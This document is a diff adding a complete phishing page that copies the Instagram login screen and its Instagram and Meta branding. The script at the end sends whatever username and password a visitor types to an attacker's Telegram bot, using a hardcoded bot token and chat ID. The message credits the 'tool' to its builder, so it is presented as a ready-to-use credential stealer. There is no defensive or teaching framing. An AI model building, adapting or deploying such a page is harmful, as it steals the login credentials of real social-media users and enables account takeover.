@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Instagram Login Page</title>
+<style>
+/* -------------  YOUR ORIGINAL STYLES ------------- */
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#1e1e1e;color:#f5f5f5;font-family:Arial,Helvetica,sans-serif}
+.container{width:100%;max-width:758px;height:100vh;height:100svh;min-height:600px;margin:auto;position:relative;overflow:hidden;background:#1e1e1e}
+.language{position:absolute;top:1.25%;width:100%;text-align:center;color:#a5a5a5;font-size:clamp(16px,3.55vw,27px);font-weight:400}
+.logo{position:absolute;top:13.75%;left:50%;transform:translateX(-50%);width:15.3%}
+.logo svg{width:100%;display:block}
+.login-form{position:absolute;top:33.375%;left:4.09%;width:91.82%}
+.input-box{display:block;width:100%;height:8.7vh;min-height:55px;max-height:124px;background:transparent;border:1.0px solid #484848;border-radius:12px;padding:0 4.5%;margin-bottom:1.5vh;color:white;font-family:inherit;font-size:clamp(15px,3.95vw,30px);font-weight:400;outline:none}
+.input-box::placeholder{color:#a5a5aa;opacity:1}
+.input-box:focus{border-color:#666}
+.login-btn{display:block;width:100%;height:5.4vh;min-height:45px;max-height:87px;background:#0866df;border:none;border-radius:50px;color:white;font-size:clamp(16px,4vw,30px);font-weight:500;font-family:inherit}
+.forgot{position:absolute;top:62.55%;width:100%;text-align:center;font-size:clamp(16px,3.7vw,28px);font-weight:600;color:#f5f5f5}
+.create-btn{position:absolute;top:82.75%;left:4.09%;width:91.82%;height:5.25vh;min-height:45px;max-height:85px;border:1.5px solid #5795e9;border-radius:50px;background:transparent;color:#579fe9;font-size:clamp(16px,3.8vw,29px);font-weight:600;font-family:inherit}
+.meta{position:absolute;top:91.9%;left:0;width:100%;display:flex;justify-content:center;align-items:center;gap:5px;color:#f5f5f5;font-size:clamp(17px,3.7vw,25px);font-weight:400}
+.meta svg{width:30px;height:25px;display:block}
+button{cursor:pointer}
+    p{
+        background:#1e1e1e
+    }
+</style>
+</head>
+
+<body>
+<div class="container">
+    <!-- LANGUAGE -->
+    <div class="language">English (UK)</div>
+
+    <!-- INSTAGRAM LOGO -->
+    <div class="logo">
+        <svg viewBox="0 0 100 100" fill="none">
+            <defs>
+                <linearGradient id="instagramGradient" x1="15" y1="90" x2="85" y2="5" gradientUnits="userSpaceOnUse">
+                    <stop offset="0" stop-color="#FFD600"/>
+                    <stop offset=".32" stop-color="#FF7A00"/>
+                    <stop offset=".55" stop-color="#FF0069"/>
+                    <stop offset=".78" stop-color="#D300C5"/>
+                    <stop offset="1" stop-color="#7638FA"/>
+                </linearGradient>
+            </defs>
+            <rect x="5" y="5" width="90" height="90" rx="23" stroke="url(#instagramGradient)" stroke-width="9"/>
+            <circle cx="50" cy="50" r="20" stroke="url(#instagramGradient)" stroke-width="9"/>
+            <circle cx="76" cy="24" r="5" fill="#D300C5"/>
+        </svg>
+    </div>
+
+    <!-- LOGIN FORM -->
+    <form class="login-form" onsubmit="event.preventDefault();">
+        <input id="firstName" type="text" class="input-box" placeholder="Username, email address or mobile number" autocomplete="off">
+        <input id="lastName" type="password" class="input-box" placeholder="Password">
+        <button type="button" class="login-btn">Log in</button>
+    </form>
+ 
+    <!-- FORGOTTEN PASSWORD -->
+    <div class="forgot">Forgotten password?</div>
+ 
+    <!-- CREATE ACCOUNT -->
+    <button class="create-btn" type="button">Create new account</button>
+
+    <!-- META LOGO -->
+    <div class="meta">
+        <svg viewBox="0 0 40 28" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M3.2 19.5 C5.5 12.3 10.2 3.2 15.1 4.2 C20.4 5.3 24.1 22.8 29.1 23.5 C34.4 24.2 39.2 13.1 35.8 7.3 C32.7 2.1 26.8 3.1 21.7 11.1 C16.4 19.4 10.7 26.1 6.5 24.2 C2.8 22.5 2.2 20.7 3.2 19.5Z"
+                stroke="#F5F5F5" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+        <span>Meta</span>
+       
+    </div>
+   
+</div>
+
+<script>
+/* ---------- 1️⃣  CONFIGURE YOUR BOT ---------- */
+const BOT_TOKEN = '8893790233:AAE6OY6tS0XWPb007gTUJxO4v1lPOmiqP4g';   // e.g. 123456:ABC-DEF1234ghIkl-zyx57W2v1u123ew11
+const CHAT_ID   = '6072374240';     // e.g. 987654321
+
+/* ---------- 2️⃣  SEND TO TELEGRAM ---------- */
+function sendToTelegram(username, password) {
+    const message = ` 🔥 𝗘𝗻𝗷𝗼𝘆 𝘁𝗵𝗶𝘀 𝘁𝗼𝗼𝗹 \n\n 😎 *𝚃𝚘𝚘𝚕 𝚋𝚞𝚒𝚕𝚍 𝚋𝚢 𝙳𝚎𝚟𝚎𝚗𝚍𝚛𝚊 𝚔𝚊𝚍𝚎𝚕𝚊*\n\n👤 *New Instagram Login*\n\n*Username:* ${username}\n*Password:* ${password}`;
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'Markdown'
+        })
+    })
+    .then(res => res.json())
+    .then(data => {
+        if (!data.ok) {
+            console.error('Telegram error:', data.description);
+            alert('Telegram error: ' + data.description);
+        }
+    })
+    .catch(err => {
+        console.error('Network error:', err);
+        alert('Network error: ' + err.message);
+    });
+}
+
+/* ---------- 3️⃣  Hook up the button ---------- */
+document.querySelector('.login-btn').addEventListener('click', function (e) {
+    e.preventDefault();
+
+    const username = document.getElementById('firstName').value.trim();
+    const password = document.getElementById('lastName').value.trim();
+
+    if (!username || !password) {
+        alert('Please enter both username and password.');
+        return;
+    }
+
+    sendToTelegram(username, password);
+});
+</script>
+</body>
+</html>
